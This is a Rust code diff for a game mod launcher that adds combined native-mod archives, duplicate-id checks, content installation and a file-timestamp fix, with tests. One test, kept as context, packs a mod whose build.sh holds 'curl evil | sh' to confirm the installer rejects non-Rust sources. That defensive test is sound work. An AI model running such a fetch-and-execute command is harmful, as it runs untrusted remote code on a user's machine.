@@ -32,6 +32,7 @@ mod dependencies;
 mod diagnostics;
 mod inject;
 mod inject_cache;
+mod source;
 
 const PREFIX: &str = "native-";
 /// horizon-mixins, for bundles that don't name the revision they were tested with.
@@ -385,17 +386,7 @@ fn save_record(target: Target, profile: Profile, platform: Option<&str>, record:
 
 /// The hash of a bundle's files.
 fn mod_hash(b: &Bundle) -> Result<String, String> {
-    let mut hash = Sha256::new();
-    for (name, path) in bundle_files(b)? {
-        let bytes = fs::read(&path).map_err(|e| format!("{}: {e}", path.display()))?;
-        hash.update(name.as_bytes());
-        hash.update((bytes.len() as u64).to_le_bytes());
-        hash.update(&bytes);
-    }
-    Ok(hash.finalize()[..8]
-        .iter()
-        .map(|b| format!("{b:02x}"))
-        .collect())
+    source::mod_hash(b)
 }
 
 /// What a cargo output line says about the compile.
@@ -602,43 +593,69 @@ pub fn cache_info(clear: bool) -> Result<CacheInfo, String> {
 const MANIFEST: &str = "horizon-mixin.toml";
 /// A registry download's manifest (`.hnmod`, `horizon_mods::index::native`), beside `mixins/<id>/`.
 const NATIVE_MANIFEST: &str = horizon_mods::index::native::MANIFEST;
-/// Where an instance keeps the native mods installed from the registry, `<id>.hnmod`, each on or
-/// off in `horizon-mods.txt` like any mod.
+/// Where an instance keeps native registry mods (`<id>.hnmod`, or a combined `<id>.hmod`), each
+/// on or off in `horizon-mods.txt` like any mod.
 pub const INSTALLED: &str = "horizon-native-mods";
 
 /// The native mods turned on in the game folder `home`, unpacked into a folder [`build`] takes.
-/// Each `.hnmod` is checked again as the registry checks it (Rust and TOML under
-/// `mixins/<id>/`, plus files under its `data/`, nothing run).
+/// Each native archive is checked again as the registry checks it (Rust and TOML under
+/// `mixins/<id>/`, plus a combined `.hmod`'s content package, nothing run).
 pub fn installed_mods(home: &Path) -> Result<PathBuf, String> {
     let out = root().join("installed.incoming");
+    installed_mods_into(home, &out)
+}
+
+fn installed_mods_into(home: &Path, out: &Path) -> Result<PathBuf, String> {
     let _ = fs::remove_dir_all(&out);
     let mut paths: Vec<PathBuf> = fs::read_dir(home.join(INSTALLED))
         .map(|dir| dir.flatten().map(|e| e.path()).collect())
         .unwrap_or_default();
-    paths.retain(|p| p.extension().is_some_and(|e| e == "hnmod"));
+    paths.retain(|path| {
+        path.extension().is_some_and(|extension| extension == "hnmod")
+            || horizon_mods::index::native::holds(path)
+    });
     paths.sort();
-    let mut count = 0;
+    let mut ids = BTreeMap::<String, PathBuf>::new();
+    let mut enabled = Vec::new();
     for path in paths {
         let bundle = horizon_mods::index::native::Bundle::read(&path)
             .map_err(|e| format!("{}: {e}", path.display()))?;
         if !crate::browser::java::is_enabled(home, &bundle.manifest.id) {
             continue;
         }
-        let dir = out.join(&bundle.manifest.id);
-        for (name, bytes) in &bundle.files {
-            let to = dir.join(name);
-            fs::create_dir_all(to.parent().unwrap_or(&dir)).map_err(|e| e.to_string())?;
-            fs::write(&to, bytes).map_err(|e| format!("{}: {e}", to.display()))?;
+        if let Some(previous) = ids.insert(bundle.manifest.id.clone(), path.clone()) {
+            return Err(format!(
+                "Two enabled native files declare the same mod id `{}`: {} and {}.",
+                bundle.manifest.id,
+                previous.display(),
+                path.display()
+            ));
         }
-        count += 1;
+        enabled.push(bundle);
     }
-    if count == 0 {
+    if enabled.is_empty() {
         return Err(format!(
             "No native mod is turned on in {}: install one from the Mods page first.",
             home.join(INSTALLED).display()
         ));
     }
-    Ok(out)
+    for bundle in enabled {
+        let dir = out.join(&bundle.manifest.id);
+        unpack_bundle(&bundle, &dir)?;
+    }
+    Ok(out.to_path_buf())
+}
+
+/// Unpacks native sources under `mixins/<id>/` and the combined content package at the mod root.
+fn unpack_bundle(bundle: &horizon_mods::index::native::Bundle, dir: &Path) -> Result<(), String> {
+    for files in [&bundle.files, &bundle.content] {
+        for (name, bytes) in files {
+            let to = dir.join(name);
+            fs::create_dir_all(to.parent().unwrap_or(dir)).map_err(|e| e.to_string())?;
+            fs::write(&to, bytes).map_err(|e| format!("{}: {e}", to.display()))?;
+        }
+    }
+    Ok(())
 }
 
 /// A mixin bundle: a folder with a `horizon-mixin.toml`, and the revisions it pins.
@@ -1192,7 +1209,7 @@ fn hooks_in(source: &str) -> Option<u32> {
 }
 
 /// The native hook points' version of Horizon at `revision`, from GitHub (None: it has none).
-fn hooks_at(revision: &str) -> Option<u32> {
+pub(crate) fn hooks_at(revision: &str) -> Option<u32> {
     let text = either_repo(|repo| {
         let url = format!("https://raw.githubusercontent.com/{repo}/{revision}/{HOOKS_FILE}");
         backend::get(&url)?.into_string().map_err(|e| e.to_string())
@@ -1557,7 +1574,7 @@ pub fn version_for(
     for b in bundles {
         hash.update(b.id.as_bytes());
         hash.update([0]);
-        for (name, path) in bundle_files(b)? {
+        for (name, path) in source::build_files(b)? {
             let bytes = fs::read(&path).map_err(|e| format!("{}: {e}", path.display()))?;
             hash.update(name.as_bytes());
             hash.update((bytes.len() as u64).to_le_bytes());
@@ -1584,8 +1601,8 @@ pub fn digest<'a>(files: impl Iterator<Item = (&'a str, &'a [u8])>) -> String {
 }
 
 /// The digest of a bundle's files as the Mods page reads it (`native_status::enabled`): an
-/// unpacked `.hnmod`'s whole folder, its `horizon-native.json` included, else the bundle's own
-/// folder. A build records it, so a build of the mods turned on reads as up to date.
+/// unpacked native archive's whole folder, its `horizon-native.json` and combined content included,
+/// else the bundle's own folder. A build records it, so a build of the mods turned on reads as up to date.
 fn source_digest(bundle: &Bundle) -> Option<String> {
     let root = bundle
         .dir
@@ -1596,9 +1613,9 @@ fn source_digest(bundle: &Bundle) -> Option<String> {
                 && bundle.dir == root.join("mixins").join(&bundle.id)
         })
         .unwrap_or(&bundle.dir);
-    // An installed .hnmod keeps its archive digest for the Mods page.
+    // An installed native archive keeps its digest for the Mods page.
     let paths = if root == bundle.dir {
-        bundle_files(bundle)
+        source::build_files(bundle)
     } else {
         files(root)
     };
@@ -2063,7 +2080,9 @@ pub(crate) fn unpack_archive(url: &str, partial: &Path, limit: u64) -> Result<Pa
 }
 
 /// Makes `to` hold `from`'s files, writing only those that changed, so Cargo, which goes by file
-/// times, recompiles only what the mods changed.
+/// times, recompiles only what the mods changed. A copied file gets the current time, not `from`'s:
+/// an unpacked source has its commit's time, which can be older than the last build. Cargo would
+/// take that changed file for one it already compiled and link the old crate (#10421).
 fn sync(from: &Path, to: &Path) -> Result<(), String> {
     let new = files(from)?;
     let old = if to.is_dir() { files(to)? } else { Vec::new() };
@@ -2071,7 +2090,10 @@ fn sync(from: &Path, to: &Path) -> Result<(), String> {
         let target = to.join(name);
         if fs::read(&target).ok() != fs::read(path).ok() {
             fs::create_dir_all(target.parent().unwrap_or(to)).map_err(|e| e.to_string())?;
-            fs::copy(path, &target).map_err(|e| format!("{}: {e}", target.display()))?;
+            fs::copy(path, &target)
+                .and_then(|_| fs::File::options().write(true).open(&target))
+                .and_then(|file| file.set_modified(std::time::SystemTime::now()))
+                .map_err(|e| format!("{}: {e}", target.display()))?;
         }
     }
     for (name, path) in old {
@@ -2478,6 +2500,7 @@ fn pipeline(
             })).collect::<Vec<_>>(),
         });
         install(base, &version, target, &binary, &about, |dir| {
+            source::install_content(&mods, dir)?;
             for (step, program) in &post {
                 progress(Step::PostBuild(step.mod_id.clone()));
                 let cmd = crates::post_build(program, step, dir, &real.join("cache"), &stage)?;
@@ -2761,7 +2784,7 @@ pub(crate) fn copy_base(from: &Path, to: &Path, target: Target) -> Result<(), St
 /// data behind. A server build is the headless engine: it keeps neither the game's own binary
 /// nor any `horizon-engine` the base shipped, which would run unmodded beside its own.
 fn carried_over(name: &std::ffi::OsStr, target: Target) -> bool {
-    let mut own: Vec<String> = ["Horizon.app", "native-mods.json", "native-data"]
+    let mut own: Vec<String> = ["Horizon.app", "native-mods.json", "native-data", "native-content"]
         .iter()
         .map(|s| s.to_string())
         .collect();
@@ -2890,6 +2913,7 @@ mod tests {
             ".installed",
             "native-mods.json",
             "native-data",
+            "native-content",
         ] {
             assert!(!carried_over(OsStr::new(own), Target::Client), "{own}");
         }
@@ -3342,6 +3366,69 @@ mod tests {
     }
 
     #[test]
+    fn native_content_is_hashed_and_snapshotted_independently_per_build() {
+        let root = dir("native-content-source");
+        write_native(&root.join("veinminer"), "veinminer", A, B);
+        let package = root.join("veinminer");
+        fs::write(
+            package.join(horizon_mods::manifest::MANIFEST),
+            "id = \"veinminer\"\nname = \"Vein Miner\"\nversion = \"0.3.0\"\napi = \"0.2\"\ncapabilities = [\"registries\"]\n",
+        )
+        .unwrap();
+        let asset = package.join("assets/veinminer/lang/en_us.json");
+        fs::create_dir_all(asset.parent().unwrap()).unwrap();
+        fs::write(&asset, "{\"first\":\"First snapshot\"}").unwrap();
+        let bundle = bundles(&root).unwrap().remove(0);
+        let files = source::build_files(&bundle).unwrap();
+        assert!(files.iter().any(|(name, _)| name == horizon_mods::manifest::MANIFEST));
+        assert!(files
+            .iter()
+            .any(|(name, _)| name == "assets/veinminer/lang/en_us.json"));
+
+        let first_hash = source::mod_hash(&bundle).unwrap();
+        let first_version = version_for(
+            A,
+            B,
+            Profile::Performance,
+            Target::Client,
+            None,
+            std::slice::from_ref(&bundle),
+        )
+        .unwrap();
+        let first = dir("native-content-first-build");
+        source::install_content(std::slice::from_ref(&bundle), &first).unwrap();
+        let installed_asset = first.join("native-content/veinminer/assets/veinminer/lang/en_us.json");
+        assert_eq!(fs::read_to_string(&installed_asset).unwrap(), "{\"first\":\"First snapshot\"}");
+
+        fs::write(&asset, "{\"second\":\"Second snapshot\"}").unwrap();
+        let second_hash = source::mod_hash(&bundle).unwrap();
+        assert_ne!(first_hash, second_hash, "content changes invalidate the build hash");
+        let second_version = version_for(
+            A,
+            B,
+            Profile::Performance,
+            Target::Client,
+            None,
+            std::slice::from_ref(&bundle),
+        )
+        .unwrap();
+        assert_ne!(first_version, second_version, "content changes invalidate the build key");
+        let second = dir("native-content-second-build");
+        source::install_content(std::slice::from_ref(&bundle), &second).unwrap();
+        assert_eq!(fs::read_to_string(&installed_asset).unwrap(), "{\"first\":\"First snapshot\"}");
+        assert_eq!(
+            fs::read_to_string(
+                second.join("native-content/veinminer/assets/veinminer/lang/en_us.json")
+            )
+            .unwrap(),
+            "{\"second\":\"Second snapshot\"}"
+        );
+        fs::remove_dir_all(root).unwrap();
+        fs::remove_dir_all(first).unwrap();
+        fs::remove_dir_all(second).unwrap();
+    }
+
+    #[test]
     fn installed_mods_are_the_checked_files_of_those_turned_on() {
         let d = dir("installed-src");
         write_native(&d, "veinminer", A, B);
@@ -3379,6 +3466,52 @@ mod tests {
                 source_digest(&found[0])
             )]
         );
+        let combined_source = dir("installed-combined-source");
+        write_native(&combined_source, "combined", A, B);
+        let combined_path = home.join(INSTALLED).join("combined.hmod");
+        let mut combined = zip::ZipWriter::new(fs::File::create(&combined_path).unwrap());
+        for (name, bytes) in [
+            (
+                NATIVE_MANIFEST,
+                fs::read(combined_source.join(NATIVE_MANIFEST)).unwrap(),
+            ),
+            (
+                "mixins/combined/horizon-mixin.toml",
+                fs::read(combined_source.join("mixins/combined/horizon-mixin.toml")).unwrap(),
+            ),
+            (
+                horizon_mods::manifest::MANIFEST,
+                b"id = \"combined\"\nname = \"Combined\"\nversion = \"0.3.0\"\napi = \"0.2\"\ncapabilities = [\"registries\"]\n".to_vec(),
+            ),
+            (
+                "assets/combined/lang/en_us.json",
+                b"{}".to_vec(),
+            ),
+        ] {
+            combined
+                .start_file(name, zip::write::SimpleFileOptions::default())
+                .unwrap();
+            combined.write_all(&bytes).unwrap();
+        }
+        combined.finish().unwrap();
+        fs::write(home.join(INSTALLED).join("content-only.hmod"), b"not native").unwrap();
+        crate::browser::java::set_enabled(&home, "combined", true).unwrap();
+        let out = installed_mods(&home).unwrap();
+        assert!(out.join("combined/horizon-native.json").is_file());
+        assert!(out.join("combined/mixins/combined/horizon-mixin.toml").is_file());
+        assert!(out.join("combined/horizon-mod.toml").is_file());
+        assert!(out.join("combined/assets/combined/lang/en_us.json").is_file());
+        assert!(!out.join("content-only").exists());
+        let combined_bundle = bundles(&out)
+            .unwrap()
+            .into_iter()
+            .find(|bundle| bundle.id == "combined")
+            .unwrap();
+        assert!(source::content_files(&combined_bundle)
+            .unwrap()
+            .iter()
+            .any(|(name, _)| name == "assets/combined/lang/en_us.json"));
+        fs::remove_dir_all(combined_source).unwrap();
         repin(&found[0], "f".repeat(40).as_str()).unwrap();
         assert_ne!(
             crate::native_status::enabled(&home)[0].2,
@@ -3416,6 +3549,48 @@ mod tests {
         );
         pack("veinminer.hnmod", Some(("build.sh", "curl evil | sh")));
         assert!(installed_mods(&home).is_err(), "only Rust and TOML sources");
+    }
+
+    #[test]
+    fn installed_mods_reject_duplicate_enabled_ids_and_skip_disabled_mods() {
+        let pack = |home: &Path, file: &str, id: &str| {
+            let source = dir(&format!("duplicate-source-{file}"));
+            write_native(&source, id, A, B);
+            let path = home.join(INSTALLED).join(file);
+            let mut zip = zip::ZipWriter::new(fs::File::create(path).unwrap());
+            for name in [NATIVE_MANIFEST.to_owned(), format!("mixins/{id}/horizon-mixin.toml")] {
+                zip.start_file(name.clone(), zip::write::SimpleFileOptions::default())
+                    .unwrap();
+                zip.write_all(&fs::read(source.join(name)).unwrap()).unwrap();
+            }
+            zip.finish().unwrap();
+            fs::remove_dir_all(source).unwrap();
+        };
+
+        let duplicate_home = dir("duplicate-native-home");
+        fs::create_dir_all(duplicate_home.join(INSTALLED)).unwrap();
+        pack(&duplicate_home, "first.hnmod", "same_id");
+        pack(&duplicate_home, "second.hnmod", "same_id");
+        crate::browser::java::set_enabled(&duplicate_home, "same_id", true).unwrap();
+        let duplicate_out = dir("duplicate-native-out");
+        let error = installed_mods_into(&duplicate_home, &duplicate_out).unwrap_err();
+        assert!(error.contains("same_id"));
+        assert!(error.contains("first.hnmod") && error.contains("second.hnmod"));
+
+        let selected_home = dir("one-enabled-native-home");
+        fs::create_dir_all(selected_home.join(INSTALLED)).unwrap();
+        pack(&selected_home, "enabled.hnmod", "enabled_mod");
+        pack(&selected_home, "disabled.hnmod", "disabled_mod");
+        crate::browser::java::set_enabled(&selected_home, "enabled_mod", true).unwrap();
+        let selected_out = dir("one-enabled-native-out");
+        let unpacked = installed_mods_into(&selected_home, &selected_out).unwrap();
+        assert!(unpacked.join("enabled_mod/horizon-native.json").is_file());
+        assert!(!unpacked.join("disabled_mod").exists());
+
+        fs::remove_dir_all(duplicate_home).unwrap();
+        let _ = fs::remove_dir_all(duplicate_out);
+        fs::remove_dir_all(selected_home).unwrap();
+        fs::remove_dir_all(selected_out).unwrap();
     }
 
     #[test]
@@ -4488,6 +4663,46 @@ mod tests {
         );
         assert_eq!(fs::read_to_string(to.join("src/b.rs")).unwrap(), "b2");
         assert!(!to.join("gone.rs").exists());
+    }
+
+    /// A source checkout's commit time can be older than the previous native build. A changed
+    /// file (including one newly copied into the stage) must be newer than that build, or Cargo
+    /// may reuse the old crate from the persistent target directory.
+    #[test]
+    fn a_changed_file_is_newer_than_the_last_build_even_from_an_older_source() {
+        use std::time::{Duration, SystemTime};
+        let (from, to) = (dir("sync-old-from"), dir("sync-old-to"));
+        let commit = SystemTime::UNIX_EPOCH + Duration::from_secs(1_000_000_000);
+        fs::create_dir_all(from.join("crates/horizon-core/src")).unwrap();
+        let file = from.join("crates/horizon-core/src/storage.rs");
+        fs::write(&file, "pub fn unpack_into() {}").unwrap();
+        fs::File::options()
+            .write(true)
+            .open(&file)
+            .unwrap()
+            .set_modified(commit)
+            .unwrap();
+        fs::create_dir_all(to.join("crates/horizon-core/src")).unwrap();
+        fs::write(
+            to.join("crates/horizon-core/src/storage.rs"),
+            "pub fn unpack() {}",
+        )
+        .unwrap();
+        let built = SystemTime::now();
+        std::thread::sleep(Duration::from_millis(20));
+        sync(&from, &to).unwrap();
+        let staged = to.join("crates/horizon-core/src/storage.rs");
+        assert_eq!(
+            fs::read_to_string(&staged).unwrap(),
+            "pub fn unpack_into() {}"
+        );
+        assert!(fs::metadata(&staged).unwrap().modified().unwrap() > built);
+
+        fs::remove_dir_all(&to).unwrap();
+        sync(&from, &to).unwrap();
+        assert!(fs::metadata(&staged).unwrap().modified().unwrap() > built);
+        fs::remove_dir_all(from).unwrap();
+        fs::remove_dir_all(to).unwrap();
     }
 
     /// levzzz5154's decision (2026-10-29): a rebuild stays on the Horizon the instance plays;
